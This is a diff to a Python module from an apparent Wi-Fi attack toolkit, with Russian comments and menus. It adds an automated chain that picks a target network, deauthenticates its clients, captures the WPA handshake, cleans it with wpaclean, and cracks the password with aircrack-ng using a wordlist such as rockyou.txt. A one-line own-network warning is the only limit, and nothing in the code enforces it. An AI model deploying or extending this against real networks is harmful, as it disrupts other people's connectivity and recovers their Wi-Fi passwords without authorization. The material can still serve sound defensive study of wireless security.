@@ -1,17 +1,20 @@
-"""Модуль захвата и проверки целостности 4-way Handshake / PMKID для аудита сетей."""
+"""Модуль захвата, очистки (wpaclean), проверки и аудита пароля 4-way Handshake / PMKID."""
 
 from __future__ import annotations
 
 import re
+import select
 import shutil
-import signal
 import subprocess
+import sys
+import tempfile
 import time
 from dataclasses import dataclass
 from datetime import datetime
 from pathlib import Path
 
 from v1wifi.core import (
+    _terminate_process_group,
     build_bash_command,
     choose_target_network,
     ensure_dir,
@@ -23,7 +26,7 @@ from v1wifi.core import (
     run_bash,
     send_desktop_notification,
 )
-from v1wifi.ui import CYAN, GRAY, GREEN, MAGENTA, YELLOW, print_box, print_gradient_banner, style
+from v1wifi.ui import CYAN, GRAY, GREEN, MAGENTA, RED, WHITE, YELLOW, print_box, print_gradient_banner, style
 
 BANNER = r'''
 ██╗░░██╗░█████╗░███╗░░██╗██████╗░░██████╗██╗░░██╗░█████╗░██╗░░██╗███████╗
@@ -35,6 +38,7 @@ BANNER = r'''
 '''
 
 HANDSHAKE_RE = re.compile(r"\((\d+)\s+handshake", re.IGNORECASE)
+KEY_FOUND_RE = re.compile(r"KEY FOUND!\s*\[\s*(.+?)\s*\]")
 
 
 @dataclass(frozen=True)
@@ -60,6 +64,7 @@ def verify_capture_file(cap_path: Path, bssid: str = "") -> CaptureCheckResult:
         try:
             proc = subprocess.run(
                 ["tshark", "-r", str(cap_path), "-Y", "eapol"],
+                stdin=subprocess.DEVNULL,
                 capture_output=True,
                 text=True,
                 timeout=15,
@@ -106,6 +111,99 @@ def verify_capture_file(cap_path: Path, bssid: str = "") -> CaptureCheckResult:
     )
 
 
+def clean_handshake_file(cap_path: Path, out_path: Path | None = None, bssid: str = "") -> tuple[bool, Path, str]:
+    """Очищает .cap от лишнего трафика через wpaclean (или tshark), оставляя чистый handshake."""
+    if not cap_path.is_file():
+        return (False, cap_path, "Исходный файл захвата не найден.")
+
+    target_out = out_path or cap_path.with_name(f"{cap_path.stem}_clean.cap")
+    if target_out.exists():
+        target_out.unlink()
+
+    if shutil.which("wpaclean"):
+        try:
+            subprocess.run(
+                ["wpaclean", str(target_out), str(cap_path)],
+                stdin=subprocess.DEVNULL,
+                capture_output=True,
+                text=True,
+                timeout=20,
+                check=False,
+            )
+        except (subprocess.SubprocessError, OSError):
+            pass
+
+    if not target_out.is_file() and shutil.which("tshark"):
+        try:
+            subprocess.run(
+                [
+                    "tshark",
+                    "-r",
+                    str(cap_path),
+                    "-Y",
+                    "eapol || wlan.fc.type_subtype == 0x08",
+                    "-w",
+                    str(target_out),
+                ],
+                stdin=subprocess.DEVNULL,
+                capture_output=True,
+                text=True,
+                timeout=20,
+                check=False,
+            )
+        except (subprocess.SubprocessError, OSError):
+            pass
+
+    if not target_out.is_file() or target_out.stat().st_size == 0:
+        return (False, target_out, "Не удалось очистить handshake (возможно, в дампе нет полного 4-way обмена).")
+
+    check = verify_capture_file(target_out, bssid=bssid)
+    if not check.valid:
+        return (False, target_out, f"Очищенный файл создан, но handshake не подтверждён: {check.details}")
+    return (True, target_out, f"Handshake очищен -> {target_out.name} ({check.details})")
+
+
+def audit_handshake_with_wordlist(
+    cap_path: Path,
+    wordlist_path: Path,
+    bssid: str = "",
+) -> tuple[bool, str, str]:
+    """Проверяет стойкость пароля захваченного handshake по словарю пользователя через aircrack-ng."""
+    if not cap_path.is_file():
+        return (False, "", "Файл захвата .cap не найден.")
+    if not wordlist_path.is_file():
+        return (False, "", f"Файл словаря не найден: {wordlist_path}")
+    if not shutil.which("aircrack-ng"):
+        return (False, "", "Утилита aircrack-ng не установлена.")
+
+    with tempfile.TemporaryDirectory(prefix="v1wifi_key_") as tmp_dir:
+        key_out = Path(tmp_dir) / "found_key.txt"
+        cmd = ["aircrack-ng", "-w", str(wordlist_path), "-l", str(key_out)]
+        if bssid:
+            cmd.extend(["-b", bssid])
+        cmd.append(str(cap_path))
+
+        print(f"[*] Проверка handshake ({cap_path.name}) по словарю {wordlist_path.name}...")
+        try:
+            proc = subprocess.run(cmd, check=False)
+        except KeyboardInterrupt:
+            return (False, "", "Проверка по словарю остановлена пользователем.")
+
+        if key_out.is_file():
+            found_key = key_out.read_text(encoding="utf-8", errors="ignore").strip()
+            if found_key:
+                send_desktop_notification(
+                    "V1Wifi Password Audit",
+                    f"Найден пароль в словаре для {cap_path.name}",
+                    urgency="critical",
+                )
+                return (True, found_key, f"Пароль найден в словаре: {found_key}")
+
+        if proc.returncode != 0:
+            return (False, "", f"aircrack-ng завершился с кодом {proc.returncode}.")
+        return (False, "", "Пароль в указанном словаре не найден.")
+
+
 def convert_to_hc22000(cap_path: Path, out_path: Path | None = None) -> tuple[bool, Path, int, str]:
     """Конвертирует .cap / .pcapng в формат hashcat 22000 (.hc22000) с помощью hcxpcapngtool."""
     if not cap_path.is_file():
@@ -117,6 +215,7 @@ def convert_to_hc22000(cap_path: Path, out_path: Path | None = None) -> tuple[bo
     try:
         proc = subprocess.run(
             ["hcxpcapngtool", "-o", str(target_out), str(cap_path)],
+            stdin=subprocess.DEVNULL,
             capture_output=True,
             text=True,
             timeout=20,
@@ -145,8 +244,30 @@ def _list_capture_files(captures_dir: Path) -> list[Path]:
     )
 
 
+def _pick_capture_file(captures_dir: Path, title: str) -> Path | None:
+    """Позволяет выбрать существующий .cap/.pcapng файл по номеру."""
+    files = _list_capture_files(captures_dir)
+    if not files:
+        print(f"[!] В папке {captures_dir} пока нет файлов .cap или .pcapng.")
+        return None
+
+    print(f"\n{title} ({captures_dir}):")
+    for idx, f in enumerate(files, start=1):
+        size_kb = max(1, (f.stat().st_size + 1023) // 1024)
+        print(f"  [{idx}] {f.name} ({size_kb} КБ)")
+
+    raw = input(f"\nВыберите номер файла (1-{len(files)}, 0=отмена): ").strip()
+    if raw == "0" or not raw:
+        return None
+    idx = parse_int_in_range(raw, 1, len(files))
+    if idx is None:
+        print("[!] Неверный номер файла.")
+        return None
+    return files[idx - 1]
+
+
 def _check_existing_captures(captures_dir: Path) -> None:
-    """Показывает файлы захвата в папке captures/ и проверяет выбранный."""
+    """Показывает файлы захвата в папке captures/ и проверяет выбранный (или все)."""
     files = _list_capture_files(captures_dir)
     if not files:
         print(f"[!] В папке {captures_dir} пока нет файлов .cap или .pcapng.")
@@ -154,7 +275,7 @@ def _check_existing_captures(captures_dir: Path) -> None:
 
     print(f"\nФайлы захвата в {captures_dir}:")
     for idx, f in enumerate(files, start=1):
-        size_kb = f.stat().st_size // 1024
+        size_kb = max(1, (f.stat().st_size + 1023) // 1024)
         print(f"  [{idx}] {f.name} ({size_kb} КБ)")
 
     raw = input(f"\nВыберите номер файла (1-{len(files)}, 0=проверить все): ").strip()
@@ -175,31 +296,6 @@ def _check_existing_captures(captures_dir: Path) -> None:
     print(f"\n[{badge}] {res.path.name}: {res.details}")
 
 
-def _convert_existing_capture(captures_dir: Path) -> None:
-    """Интерактивно выбирает .cap/.pcapng файл по номеру и конвертирует его в .hc22000."""
-    files = _list_capture_files(captures_dir)
-    if not files:
-        print(f"[!] В папке {captures_dir} пока нет файлов .cap или .pcapng.")
-        return
-
-    print(f"\nФайлы для конвертации в {captures_dir}:")
-    for idx, f in enumerate(files, start=1):
-        size_kb = f.stat().st_size // 1024
-        print(f"  [{idx}] {f.name} ({size_kb} КБ)")
-
-    raw = input(f"\nВыберите номер файла (1-{len(files)}): ").strip()
-    idx = parse_int_in_range(raw, 1, len(files))
-    if idx is None:
-        print("[!] Неверный номер файла.")
-        return
-
-    ok, out_path, count, details = convert_to_hc22000(files[idx - 1])
-    badge = style("OK", GREEN) if ok else style("ERR", YELLOW)
-    print(f"\n[{badge}] {details}")
-    if ok:
-        print(f"    Путь: {out_path} (записей: {count})")
-
-
 def run_smart_handshake_capture(
     iface: str,
     bssid: str,
@@ -207,113 +303,204 @@ def run_smart_handshake_capture(
     prefix: Path,
     timeout_sec: int,
     send_pulse: bool = False,
+    client_mac: str = "",
 ) -> CaptureCheckResult | None:
-    """Захватывает трафик с периодической проверкой .cap и автоостановкой при поимке handshake."""
+    """Захватывает трафик с таймером, досрочной остановкой по Enter и автоостановкой при поимке handshake."""
     if not shutil.which("airodump-ng"):
         print("[!] Утилита airodump-ng не найдена.")
         return None
 
     cmd = build_bash_command("handshake_capture", iface, bssid, channel, str(prefix), "0")
-    proc = subprocess.Popen(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    proc = subprocess.Popen(
+        cmd,
+        stdin=subprocess.DEVNULL,
+        stdout=subprocess.DEVNULL,
+        stderr=subprocess.DEVNULL,
+        start_new_session=True,
+    )
     cap_file = Path(f"{prefix}-01.cap")
     start_ts = time.monotonic()
+    last_check_ts = start_ts
     pulse_sent = False
+    is_tty = sys.stdin.isatty() and sys.stdout.isatty()
 
-    print(f"[*] Умный захват для {bssid} (CH {channel}) — автоостановка при появлении handshake...")
+    print(f"[*] Захват handshake для {bssid} (CH {channel}) — автоостановка при поимке [Enter — стоп]...")
     try:
         while proc.poll() is None:
-            time.sleep(3)
-            elapsed = time.monotonic() - start_ts
+            now = time.monotonic()
+            elapsed = int(now - start_ts)
 
-            if send_pulse and not pulse_sent and elapsed >= 4:
+            if is_tty:
+                t_txt = f"{elapsed}/{timeout_sec}с" if timeout_sec > 0 else f"{elapsed}с"
+                print(f"\r[*] Ожидание handshake: {t_txt} [Enter — завершить]   ", end="", flush=True)
+
+            if send_pulse and not pulse_sent and elapsed >= 3:
                 pulse_sent = True
-                print("[*] Отправка короткого проверочного импульса переподключения (2 пакета)...")
-                run_bash("deauth", bssid, iface, channel, "2", quiet=True)
+                if is_tty:
+                    print()
+                print("[*] Отправка короткого импульса деаутентификации (3 пакета) для переподключения...")
+                args = [bssid, iface, channel, "3"]
+                if client_mac:
+                    args.append(client_mac)
+                run_bash("deauth", *args, quiet=True)
 
-            if cap_file.is_file():
-                check = verify_capture_file(cap_file, bssid=bssid)
-                if check.valid:
-                    print(style(f"[+] {check.details}", GREEN))
-                    send_desktop_notification("V1Wifi Handshake", f"Пойман handshake для {bssid}")
-                    return check
+            if now - last_check_ts >= 3:
+                last_check_ts = now
+                if cap_file.is_file():
+                    check = verify_capture_file(cap_file, bssid=bssid)
+                    if check.valid:
+                        if is_tty:
+                            print()
+                        print(style(f"[+] {check.details}", GREEN))
+                        send_desktop_notification("V1Wifi Handshake", f"Пойман handshake для {bssid}")
+                        return check
 
             if timeout_sec > 0 and elapsed >= timeout_sec:
+                if is_tty:
+                    print()
                 print(f"[!] Достигнут таймаут ожидания ({timeout_sec}с).")
                 break
+
+            if sys.stdin.isatty():
+                ready, _, _ = select.select([sys.stdin], [], [], 0.3)
+                if ready:
+                    sys.stdin.readline()
+                    if is_tty:
+                        print()
+                    print("[*] Ожидание остановлено пользователем.")
+                    break
+            else:
+                time.sleep(0.3)
     except KeyboardInterrupt:
+        if is_tty:
+            print()
         print("\n[*] Захват остановлен пользователем.")
     finally:
-        if proc.poll() is None:
-            try:
-                proc.send_signal(signal.SIGINT)
-                proc.wait(timeout=3)
-            except (subprocess.SubprocessError, OSError):
-                proc.kill()
+        _terminate_process_group(proc)
 
     return verify_capture_file(cap_file, bssid=bssid) if cap_file.is_file() else None
 
 
+def _prompt_wordlist_and_audit(cap_path: Path, bssid: str = "") -> None:
+    """Запрашивает путь к словарю у пользователя и запускает проверку пароля по списку."""
+    default_wl = "/usr/share/wordlists/rockyou.txt" if Path("/usr/share/wordlists/rockyou.txt").is_file() else ""
+    raw_wl = prompt_with_default("Укажите путь к файлу со словарём паролей (Enter — пропустить)", default_wl)
+    if not raw_wl:
+        return
+    wl_path = Path(raw_wl).expanduser()
+    found, key, details = audit_handshake_with_wordlist(cap_path, wl_path, bssid=bssid)
+    if found:
+        print(style(f"\n[!] {details}", GREEN))
+    else:
+        print(style(f"\n[*] {details}", YELLOW))
+
+
+def _run_deauth_capture_clean_bruteforce(config: dict[str, object], captures_dir: Path) -> None:
+    """Полный цикл: выбор сети по № -> перехват с deauth -> очистка wpaclean -> проверка по словарю."""
+    print(style("[!] Используйте данный режим только для проверки пароля собственной Wi-Fi сети.\n", YELLOW))
+    iface = ensure_monitor_interface(config)
+    if not iface:
+        return
+
+    net = choose_target_network(iface, allow_all=False, allow_manual=True)
+    if net is None:
+        return
+
+    channel = net.channel
+    while not is_valid_channel(channel):
+        channel = prompt_with_default("Введите канал сети (1-14 или 32-177)", "1")
+
+    client_mac = ""
+    if net.clients:
+        print(f"\nКлиенты в сети {net.essid}:")
+        print("  [0] Все клиенты (broadcast)")
+        for idx, cl in enumerate(net.clients, start=1):
+            print(f"  [{idx}] {cl.mac} (PWR={cl.power})")
+        raw_cl = prompt_with_default("Выберите клиента для деаутентификации", "0")
+        c_idx = parse_int_in_range(raw_cl, 1, len(net.clients))
+        if c_idx is not None:
+            client_mac = net.clients[c_idx - 1].mac
+
+    raw_dur = prompt_with_default("Таймаут ожидания handshake в сек (0 = до поимки/Enter)", "45")
+    duration = parse_int_in_range(raw_dur, 0, 3600) or 0
+
+    stamp = datetime.now().strftime("%Y%m%d_%H%M%S")
+    safe_ssid = re.sub(r"[^A-Za-z0-9_-]+", "_", net.essid)[:20] or "net"
+    prefix = captures_dir / f"hs_{safe_ssid}_{stamp}"
+
+    res = run_smart_handshake_capture(
+        iface,
+        net.bssid,
+        channel,
+        prefix,
+        duration,
+        send_pulse=True,
+        client_mac=client_mac,
+    )
+    if res is None or not res.valid:
+        print(style("[!] Полный handshake не зафиксирован — очистка и проверка по словарю пропущены.", RED))
+        return
+
+    print(style("\n[*] Шаг 2: Очистка handshake (wpaclean)...", CYAN))
+    cleaned_ok, clean_path, clean_msg = clean_handshake_file(res.path, bssid=net.bssid)
+    print(f"    {clean_msg}")
+    target_for_audit = clean_path if cleaned_ok else res.path
+
+    print(style("\n[*] Шаг 3: Проверка пароля по словарю (aircrack-ng)...", CYAN))
+    _prompt_wordlist_and_audit(target_for_audit, bssid=net.bssid)
+
+
 def main() -> None:
-    """Меню захвата и проверки целостности Handshake / PMKID."""
-    print_gradient_banner(BANNER, "Захват и проверка целостности WPA Handshake / PMKID")
+    """Меню захвата, очистки (wpaclean), конвертации и проверки пароля по словарю."""
+    print_gradient_banner(BANNER, "Захват, очистка (wpaclean) и аудит пароля Handshake / PMKID")
     config = load_config()
     captures_dir = ensure_dir(str(config.get("captures_dir", "captures")))
 
     rows = [
-        f"{style('[1]', MAGENTA)}  Целевой захват Handshake (airodump-ng + выбор сети по №)",
-        f"{style('[2]', MAGENTA)}  Захват PMKID / EAPOL через hcxdumptool",
-        f"{style('[3]', MAGENTA)}  Проверить уже сохранённые .cap / .pcapng в captures/",
-        f"{style('[4]', MAGENTA)}  Конвертировать .cap / .pcapng в .hc22000 (hcxpcapngtool)",
+        f"{style('[1]', MAGENTA)}  Перехват Handshake (Deauth) + Очистка + Проверка по словарю",
+        f"{style('[2]', MAGENTA)}  Обычный захват Handshake (airodump-ng + выбор сети по №)",
+        f"{style('[3]', MAGENTA)}  Захват PMKID / EAPOL через hcxdumptool",
+        f"{style('[4]', MAGENTA)}  Проверить целостность .cap / .pcapng в captures/",
+        f"{style('[5]', MAGENTA)}  Очистить существующий .cap от лишних пакетов (wpaclean)",
+        f"{style('[6]', MAGENTA)}  Проверить существующий .cap по словарю паролей (aircrack-ng)",
+        f"{style('[7]', MAGENTA)}  Конвертировать .cap / .pcapng в .hc22000 (hcxpcapngtool)",
         "---",
         f"{style('[0]', GRAY)}  Назад",
     ]
-    print_box("ЗАХВАТ И ПРОВЕРКА HANDSHAKE", rows, width=74, border_color=CYAN)
-    choice = input(style("\n❯ Выберите действие: ", CYAN)).strip()
+    print_box("HANDSHAKE / CLEAN / WORDLIST AUDIT", rows, width=76, border_color=CYAN)
+    choice = input(style("\n❯ Выберите действие [1]: ", CYAN)).strip() or "1"
 
     if choice == "0":
         return
 
-    if choice == "3":
-        _check_existing_captures(captures_dir)
-        return
-
-    if choice == "4":
-        _convert_existing_capture(captures_dir)
-        return
-
     if choice == "1":
+        _run_deauth_capture_clean_bruteforce(config, captures_dir)
+        return
+
+    if choice == "2":
         iface = ensure_monitor_interface(config)
         if not iface:
             return
         net = choose_target_network(iface, allow_all=False, allow_manual=True)
         if net is None:
             return
-
         channel = net.channel
         while not is_valid_channel(channel):
             channel = prompt_with_default("Введите канал сети (1-14 или 32-177)", "1")
-
-        raw_dur = prompt_with_default("Таймаут ожидания в сек (0 = до поимки или Ctrl+C)", "45")
+        raw_dur = prompt_with_default("Таймаут ожидания в сек (0 = до поимки или Enter)", "45")
         duration = parse_int_in_range(raw_dur, 0, 3600) or 0
-        pulse_ans = input("Отправить короткий проверочный импульс (2 deauth) для ускорения? (y/N): ").strip().lower()
-        send_pulse = pulse_ans in {"y", "yes", "д", "да"}
-
         stamp = datetime.now().strftime("%Y%m%d_%H%M%S")
         safe_ssid = re.sub(r"[^A-Za-z0-9_-]+", "_", net.essid)[:20] or "net"
         prefix = captures_dir / f"hs_{safe_ssid}_{stamp}"
-
-        res = run_smart_handshake_capture(iface, net.bssid, channel, prefix, duration, send_pulse=send_pulse)
+        res = run_smart_handshake_capture(iface, net.bssid, channel, prefix, duration, send_pulse=False)
         if res is not None:
             print(f"\n[*] Итог проверки {res.path.name}: {res.details}")
-        else:
-            print("[!] Файл .cap не сформировался (возможно, захват был прерван слишком рано).")
         return
 
-    if choice == "2":
+    if choice == "3":
         if not shutil.which("hcxdumptool"):
             print("[!] Утилита hcxdumptool не установлена (см. install.sh или README.md).")
             return
-
         iface = ensure_monitor_interface(config)
         if not iface:
             return
@@ -322,11 +509,39 @@ def main() -> None:
         duration = parse_int_in_range(raw_dur, 5, 3600) or 30
         stamp = datetime.now().strftime("%Y%m%d_%H%M%S")
         outfile = captures_dir / f"hcx_{stamp}.pcapng"
-
         run_bash("hcx_capture", iface, ch_spec, str(outfile), str(duration))
         if outfile.is_file():
             res = verify_capture_file(outfile)
             print(f"\n[*] Результат проверки {outfile.name}: {res.details}")
+        return
+
+    if choice == "4":
+        _check_existing_captures(captures_dir)
+        return
+
+    if choice == "5":
+        picked = _pick_capture_file(captures_dir, "Выберите .cap для очистки через wpaclean")
+        if picked is not None:
+            ok, out_p, msg = clean_handshake_file(picked)
+            print(style(f"\n[{'OK' if ok else 'ERR'}] {msg}", GREEN if ok else YELLOW))
+            if ok:
+                print(f"    Файл: {out_p}")
+        return
+
+    if choice == "6":
+        picked = _pick_capture_file(captures_dir, "Выберите .cap для проверки по словарю")
+        if picked is not None:
+            _prompt_wordlist_and_audit(picked)
+        return
+
+    if choice == "7":
+        picked = _pick_capture_file(captures_dir, "Выберите файл для конвертации в .hc22000")
+        if picked is not None:
+            ok, out_path, count, details = convert_to_hc22000(picked)
+            badge = style("OK", GREEN) if ok else style("ERR", YELLOW)
+            print(f"\n[{badge}] {details}")
+            if ok:
+                print(f"    Путь: {out_path} (записей: {count})")
         return
 
     print("[!] Неверный выбор.")
